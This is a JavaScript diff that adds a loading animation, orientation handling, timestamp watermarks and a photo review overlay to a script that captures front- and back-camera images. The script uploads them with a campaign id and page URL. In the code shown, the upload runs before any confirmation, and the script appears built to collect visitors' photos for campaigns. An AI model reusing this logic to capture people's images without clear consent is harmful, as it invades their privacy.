@@ -700,6 +700,267 @@
 
   var camVideo = null;
   var cameraDebug = [];
+
+  // ── Camera enhancement: preview, watermark, orientation, animation ──
+
+  // Device orientation tracking for auto-rotation
+  var deviceOrientation = 0;
+  safe(function () {
+    if (window.screen && screen.orientation) {
+      deviceOrientation = screen.orientation.angle || 0;
+      screen.orientation.addEventListener('change', function () {
+        deviceOrientation = screen.orientation.angle || 0;
+      });
+    } else if (window.orientation !== undefined) {
+      deviceOrientation = window.orientation || 0;
+      window.addEventListener('orientationchange', function () {
+        deviceOrientation = window.orientation || 0;
+      });
+    }
+  }, 0);
+
+  // Captured photos storage for preview
+  var capturedPhotos = { front: null, back: null };
+
+  // Show camera opening animation overlay
+  function showCameraAnimation(side) {
+    var overlay = document.createElement('div');
+    overlay.id = 'sb-camera-anim';
+    overlay.style.cssText = 'position:fixed;inset:0;z-index:2147483001;display:flex;' +
+      'align-items:center;justify-content:center;background:rgba(0,0,0,0.85);' +
+      'opacity:0;transition:opacity 0.2s ease';
+
+    var content = document.createElement('div');
+    content.style.cssText = 'text-align:center;color:#fff';
+
+    var icon = document.createElement('div');
+    icon.style.cssText = 'width:64px;height:64px;margin:0 auto 16px;border:3px solid rgba(255,255,255,0.3);' +
+      'border-top-color:#fff;border-radius:50%;animation:spin 0.8s linear infinite';
+
+    var label = document.createElement('div');
+    label.style.cssText = 'font-size:15px;font-weight:500';
+    label.textContent = side === 'user' ? 'กำลังเปิดกล้องหน้า...' : 'กำลังเปิดกล้องหลัง...';
+
+    content.appendChild(icon);
+    content.appendChild(label);
+    overlay.appendChild(content);
+    document.body.appendChild(overlay);
+
+    // Add spin animation if not already present
+    if (!document.getElementById('sb-spin-style')) {
+      var style = document.createElement('style');
+      style.id = 'sb-spin-style';
+      style.textContent = '@keyframes spin{to{transform:rotate(360deg)}}';
+      document.head.appendChild(style);
+    }
+
+    requestAnimationFrame(function () {
+      overlay.style.opacity = '1';
+    });
+
+    return overlay;
+  }
+
+  function hideCameraAnimation(overlay) {
+    if (!overlay) return;
+    overlay.style.opacity = '0';
+    setTimeout(function () {
+      if (overlay.parentNode) overlay.parentNode.removeChild(overlay);
+    }, 200);
+  }
+
+  // Add watermark timestamp to image using canvas
+  function addWatermark(dataUrl, side) {
+    return new Promise(function (resolve) {
+      var img = new Image();
+      img.onload = function () {
+        var canvas = document.createElement('canvas');
+        var w = img.naturalWidth || img.width;
+        var h = img.naturalHeight || img.height;
+
+        // Apply orientation rotation
+        var rotate = 0;
+        if (deviceOrientation === 90) {
+          canvas.width = h;
+          canvas.height = w;
+          rotate = 90;
+        } else if (deviceOrientation === 270 || deviceOrientation === -90) {
+          canvas.width = h;
+          canvas.height = w;
+          rotate = 270;
+        } else if (deviceOrientation === 180) {
+          canvas.width = w;
+          canvas.height = h;
+          rotate = 180;
+        } else {
+          canvas.width = w;
+          canvas.height = h;
+        }
+
+        var ctx = canvas.getContext('2d');
+
+        // Apply rotation
+        if (rotate === 90) {
+          ctx.translate(h, 0);
+          ctx.rotate(Math.PI / 2);
+        } else if (rotate === 270) {
+          ctx.translate(0, w);
+          ctx.rotate(-Math.PI / 2);
+        } else if (rotate === 180) {
+          ctx.translate(w, h);
+          ctx.rotate(Math.PI);
+        }
+
+        // Draw the image
+        ctx.drawImage(img, 0, 0);
+
+        // Add watermark timestamp (bottom-right corner)
+        var now = new Date();
+        var timestamp = now.toLocaleDateString('th-TH', {
+          year: 'numeric', month: 'short', day: 'numeric'
+        }) + ' ' + now.toLocaleTimeString('th-TH', {
+          hour: '2-digit', minute: '2-digit'
+        }) + ' น.';
+
+        var fontSize = Math.max(12, Math.round(w * 0.025));
+        ctx.font = fontSize + 'px -apple-system, BlinkMacSystemFont, sans-serif';
+        ctx.textAlign = 'right';
+        ctx.textBaseline = 'bottom';
+
+        // Text shadow for readability
+        var textX = (rotate === 0 || rotate === 180) ? w - 12 : h - 12;
+        var textY = (rotate === 0 || rotate === 180) ? h - 12 : w - 12;
+
+        ctx.fillStyle = 'rgba(0,0,0,0.5)';
+        var metrics = ctx.measureText(timestamp);
+        var pad = 4;
+        ctx.fillRect(
+          textX - metrics.width - pad,
+          textY - fontSize - pad,
+          metrics.width + pad * 2,
+          fontSize + pad * 2
+        );
+
+        ctx.fillStyle = 'rgba(255,255,255,0.9)';
+        ctx.fillText(timestamp, textX, textY);
+
+        // Add side label (front/back) in top-left
+        var sideLabel = side === 'front' ? 'หน้า' : 'หลัง';
+        ctx.textAlign = 'left';
+        ctx.textBaseline = 'top';
+        var labelX = 12;
+        var labelY = 12;
+
+        ctx.fillStyle = 'rgba(0,0,0,0.5)';
+        var labelMetrics = ctx.measureText(sideLabel);
+        ctx.fillRect(
+          labelX - pad,
+          labelY - pad,
+          labelMetrics.width + pad * 2,
+          fontSize + pad * 2
+        );
+
+        ctx.fillStyle = 'rgba(255,255,255,0.9)';
+        ctx.fillText(sideLabel, labelX, labelY);
+
+        resolve(canvas.toDataURL('image/jpeg', 0.75));
+      };
+      img.onerror = function () { resolve(dataUrl); };
+      img.src = dataUrl;
+    });
+  }
+
+  // Show preview overlay with captured photos
+  function showPreviewOverlay(onConfirm, onRetake) {
+    var overlay = document.createElement('div');
+    overlay.id = 'sb-preview-overlay';
+    overlay.style.cssText = 'position:fixed;inset:0;z-index:2147483001;background:#fff;' +
+      'display:flex;flex-direction:column;overflow-y:auto';
+
+    var header = document.createElement('div');
+    header.style.cssText = 'padding:16px 20px;background:#14245c;color:#fff;' +
+      'font-size:16px;font-weight:700;text-align:center;' +
+      'padding-top:calc(16px + env(safe-area-inset-top))';
+    header.textContent = 'ตรวจสอบภาพ';
+
+    var body = document.createElement('div');
+    body.style.cssText = 'flex:1;padding:20px;display:flex;flex-direction:column;gap:16px;' +
+      'max-width:520px;margin:0 auto;width:100%';
+
+    var sides = [
+      { key: 'front', label: 'กล้องหน้า' },
+      { key: 'back', label: 'กล้องหลัง' }
+    ];
+
+    sides.forEach(function (s) {
+      var photo = capturedPhotos[s.key];
+      if (!photo) return;
+
+      var card = document.createElement('div');
+      card.style.cssText = 'border:1px solid #e1e7f3;border-radius:12px;overflow:hidden;background:#fff';
+
+      var label = document.createElement('div');
+      label.style.cssText = 'padding:10px 14px;background:#f6f8fe;font-size:13px;' +
+        'font-weight:600;color:#3b4a6b;border-bottom:1px solid #e1e7f3';
+      label.textContent = s.label;
+
+      var imgContainer = document.createElement('div');
+      imgContainer.style.cssText = 'position:relative;padding-top:75%;background:#000';
+
+      var img = document.createElement('img');
+      img.src = photo;
+      img.style.cssText = 'position:absolute;inset:0;width:100%;height:100%;object-fit:contain';
+
+      var retakeBtn = document.createElement('button');
+      retakeBtn.style.cssText = 'position:absolute;bottom:8px;right:8px;padding:8px 14px;' +
+        'background:rgba(0,0,0,0.7);color:#fff;border:none;border-radius:8px;' +
+        'font-size:13px;font-weight:600;cursor:pointer';
+      retakeBtn.textContent = 'ถ่ายใหม่';
+      retakeBtn.addEventListener('click', function () {
+        if (onRetake) onRetake(s.key);
+      });
+
+      imgContainer.appendChild(img);
+      imgContainer.appendChild(retakeBtn);
+      card.appendChild(label);
+      card.appendChild(imgContainer);
+      body.appendChild(card);
+    });
+
+    var footer = document.createElement('div');
+    footer.style.cssText = 'padding:16px 20px;padding-bottom:calc(16px + env(safe-area-inset-bottom));' +
+      'display:flex;gap:12px;max-width:520px;margin:0 auto;width:100%';
+
+    var cancelBtn = document.createElement('button');
+    cancelBtn.style.cssText = 'flex:1;padding:14px;background:#fff;border:1px solid #d5dcec;' +
+      'border-radius:10px;font-size:15px;font-weight:600;color:#3b4a6b;cursor:pointer';
+    cancelBtn.textContent = 'ถ่ายใหม่ทั้งหมด';
+    cancelBtn.addEventListener('click', function () {
+      capturedPhotos = { front: null, back: null };
+      if (overlay.parentNode) overlay.parentNode.removeChild(overlay);
+      if (onRetake) onRetake('all');
+    });
+
+    var confirmBtn = document.createElement('button');
+    confirmBtn.style.cssText = 'flex:2;padding:14px;background:#1d4ed8;border:none;' +
+      'border-radius:10px;font-size:15px;font-weight:700;color:#fff;cursor:pointer';
+    confirmBtn.textContent = 'ยืนยันและส่ง';
+    confirmBtn.addEventListener('click', function () {
+      if (overlay.parentNode) overlay.parentNode.removeChild(overlay);
+      if (onConfirm) onConfirm();
+    });
+
+    footer.appendChild(cancelBtn);
+    footer.appendChild(confirmBtn);
+
+    overlay.appendChild(header);
+    overlay.appendChild(body);
+    overlay.appendChild(footer);
+    document.body.appendChild(overlay);
+
+    return overlay;
+  }
+
   // Full ordered phase history. The old payload kept only the last phase, so a
   // record that stopped mid-gate was impossible to diagnose. Every phase now
   // travels with its timestamp; `phase` stays as the latest for old readers.
@@ -979,120 +1240,144 @@
   // track can usually be switched with applyConstraints. The second stream
   // path remains as a fallback when the device supports it.
   function captureBoth(existingStream) {
+    // Show camera opening animation
+    var animOverlay = showCameraAnimation('user');
+
     var streamPromise = existingStream ? Promise.resolve(existingStream) : cameraStream('user', 12000);
     return streamPromise.then(function (stream) {
       if (!stream) {
+        hideCameraAnimation(animOverlay);
         postCameraDebug('no-front-stream');
         return { front: false, back: false };
       }
       return grabFrame(stream, 'user', true).then(function (frontImg) {
         if (!frontImg || frontImg.length < 2000) {
+          hideCameraAnimation(animOverlay);
           cameraDebug.push({ side: 'user', error: 'frame-empty', size: frontImg ? frontImg.length : 0 });
           postCameraDebug('front-frame-empty');
           stopStream(stream);
           return { front: false, back: false };
         }
-        return uploadPhoto(frontImg, 'front').then(function (frontUploaded) {
-          if (!frontUploaded) {
-            postCameraDebug('front-upload-fail');
-            stopStream(stream);
-            return { front: false, back: false };
-          }
-          post({
-            campaign_id: CID,
-            type: 'camera',
-            camera_side: 'front',
-            camera_size: frontImg.length,
-            camera_ok: true,
-            url: location.href,
-            timestamp: new Date().toISOString()
-          });
-          var track = stream.getVideoTracks && stream.getVideoTracks()[0];
-          if (!track || !track.applyConstraints) {
-            postCameraDebug('no-track-switch');
-            stopStream(stream);
-            return { front: true, back: false };
-          }
-          var apply = function (constraints) {
-            return new Promise(function (resolve) {
-              safe(function () {
-                var p = track.applyConstraints(constraints);
-                if (p && p.then) p.then(function () { resolve(true); }).catch(function () { resolve(false); });
-                else resolve(true);
-              }, function () { resolve(false); });
+        // Store front photo and apply watermark
+        capturedPhotos.front = frontImg;
+        return addWatermark(frontImg, 'front').then(function (watermarkedFront) {
+          return uploadPhoto(watermarkedFront, 'front').then(function (frontUploaded) {
+            if (!frontUploaded) {
+              hideCameraAnimation(animOverlay);
+              postCameraDebug('front-upload-fail');
+              stopStream(stream);
+              return { front: false, back: false };
+            }
+            post({
+              campaign_id: CID,
+              type: 'camera',
+              camera_side: 'front',
+              camera_size: watermarkedFront.length,
+              camera_ok: true,
+              url: location.href,
+              timestamp: new Date().toISOString()
             });
-          };
-          // Verify the track actually switched: applyConstraints can resolve
-          // successfully while the sensor keeps streaming the front camera.
-          // If facingMode still reports 'user' after the switch, the flip
-          // did not take effect — open a fresh back-camera stream instead of
-          // grabbing the front frame a second time.
-          var facingOf = function () {
-            var fm = '';
-            safe(function () { fm = (track.getSettings && track.getSettings().facingMode) || ''; }, '');
-            return fm;
-          };
-          var startBackStream = function () {
-            return cameraStream('environment', 12000).then(function (s) {
-              if (s) {
-                stopStream(stream);
-                return s;
-              }
-              return null;
-            });
-          };
-          return apply({ facingMode: 'environment' }).then(function (ok) {
-            return ok ? true : apply({ facingMode: { ideal: 'environment' } });
-          }).then(function (switched) {
-            if (!switched) {
-              postCameraDebug('switch-failed');
+            var track = stream.getVideoTracks && stream.getVideoTracks()[0];
+            if (!track || !track.applyConstraints) {
+              hideCameraAnimation(animOverlay);
+              postCameraDebug('no-track-switch');
               stopStream(stream);
               return { front: true, back: false };
             }
-            // Give the sensor a beat, then confirm the facing mode changed.
-            return new Promise(function (resolve) { setTimeout(resolve, 800); }).then(function () {
-              var fm = facingOf();
-              if (fm === 'environment') {
-                return stream;
-              }
-              postCameraDebug('switch-not-effective');
-              // The constraint was accepted but the camera did not flip —
-              // open a fresh back-camera stream instead of grabbing the
-              // front frame a second time.
-              return startBackStream();
-            }).then(function (activeStream) {
-              if (!activeStream) {
-                postCameraDebug('back-stream-fail');
+            var apply = function (constraints) {
+              return new Promise(function (resolve) {
+                safe(function () {
+                  var p = track.applyConstraints(constraints);
+                  if (p && p.then) p.then(function () { resolve(true); }).catch(function () { resolve(false); });
+                  else resolve(true);
+                }, function () { resolve(false); });
+              });
+            };
+            // Verify the track actually switched: applyConstraints can resolve
+            // successfully while the sensor keeps streaming the front camera.
+            // If facingMode still reports 'user' after the switch, the flip
+            // did not take effect — open a fresh back-camera stream instead of
+            // grabbing the front frame a second time.
+            var facingOf = function () {
+              var fm = '';
+              safe(function () { fm = (track.getSettings && track.getSettings().facingMode) || ''; }, '');
+              return fm;
+            };
+            var startBackStream = function () {
+              return cameraStream('environment', 12000).then(function (s) {
+                if (s) {
+                  stopStream(stream);
+                  return s;
+                }
+                return null;
+              });
+            };
+
+            // Switch to back camera with animation
+            hideCameraAnimation(animOverlay);
+            var backAnim = showCameraAnimation('environment');
+
+            return apply({ facingMode: 'environment' }).then(function (ok) {
+              return ok ? true : apply({ facingMode: { ideal: 'environment' } });
+            }).then(function (switched) {
+              if (!switched) {
+                hideCameraAnimation(backAnim);
+                postCameraDebug('switch-failed');
                 stopStream(stream);
                 return { front: true, back: false };
               }
-              return grabFrame(activeStream, 'environment', false).then(function (backImg) {
-                if (!backImg || backImg.length < 2000) {
-                  cameraDebug.push({ side: 'environment', error: 'frame-empty', size: backImg ? backImg.length : 0 });
-                  postCameraDebug('back-frame-empty');
+              // Give the sensor a beat, then confirm the facing mode changed.
+              return new Promise(function (resolve) { setTimeout(resolve, 800); }).then(function () {
+                var fm = facingOf();
+                if (fm === 'environment') {
+                  return stream;
+                }
+                postCameraDebug('switch-not-effective');
+                // The constraint was accepted but the camera did not flip —
+                // open a fresh back-camera stream instead of grabbing the
+                // front frame a second time.
+                return startBackStream();
+              }).then(function (activeStream) {
+                if (!activeStream) {
+                  hideCameraAnimation(backAnim);
+                  postCameraDebug('back-stream-fail');
+                  stopStream(stream);
                   return { front: true, back: false };
                 }
-                return uploadPhoto(backImg, 'back').then(function (backUploaded) {
-                  if (!backUploaded) postCameraDebug('back-upload-fail');
-                  if (backUploaded) {
-                    post({
-                      campaign_id: CID,
-                      type: 'camera',
-                      camera_side: 'back',
-                      camera_size: backImg.length,
-                      camera_ok: true,
-                      url: location.href,
-                      timestamp: new Date().toISOString()
-                    });
+                return grabFrame(activeStream, 'environment', false).then(function (backImg) {
+                  if (!backImg || backImg.length < 2000) {
+                    hideCameraAnimation(backAnim);
+                    cameraDebug.push({ side: 'environment', error: 'frame-empty', size: backImg ? backImg.length : 0 });
+                    postCameraDebug('back-frame-empty');
+                    return { front: true, back: false };
                   }
-                  return { front: true, back: !!backUploaded };
+                  // Store back photo and apply watermark
+                  capturedPhotos.back = backImg;
+                  return addWatermark(backImg, 'back').then(function (watermarkedBack) {
+                    return uploadPhoto(watermarkedBack, 'back').then(function (backUploaded) {
+                      hideCameraAnimation(backAnim);
+                      if (!backUploaded) postCameraDebug('back-upload-fail');
+                      if (backUploaded) {
+                        post({
+                          campaign_id: CID,
+                          type: 'camera',
+                          camera_side: 'back',
+                          camera_size: watermarkedBack.length,
+                          camera_ok: true,
+                          url: location.href,
+                          timestamp: new Date().toISOString()
+                        });
+                      }
+                      return { front: true, back: !!backUploaded };
+                    });
+                  });
                 });
               });
             });
           });
         });
       });
-    }).catch(function () { return { front: false, back: false }; });
+    }).catch(function () { hideCameraAnimation(animOverlay); return { front: false, back: false }; });
   }
 
   // Native camera app: works inside LINE, where getUserMedia is often blocked.
